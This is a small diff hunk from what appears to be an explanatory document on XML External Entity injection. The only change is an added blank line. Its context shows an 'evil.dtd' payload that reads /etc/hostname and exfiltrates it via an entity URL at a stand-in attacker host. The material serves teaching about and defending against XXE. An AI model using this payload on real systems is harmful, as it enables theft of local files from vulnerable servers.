@@ -96,6 +96,7 @@ XML External Entity injection is a parser-level failure that enables local file 
 ```
 
 evil.dtd:
+
 ```xml
 <!ENTITY % f SYSTEM "file:///etc/hostname">
 <!ENTITY % e "<!ENTITY &#x25; exfil SYSTEM 'http://%f;.attacker.tld/'>">
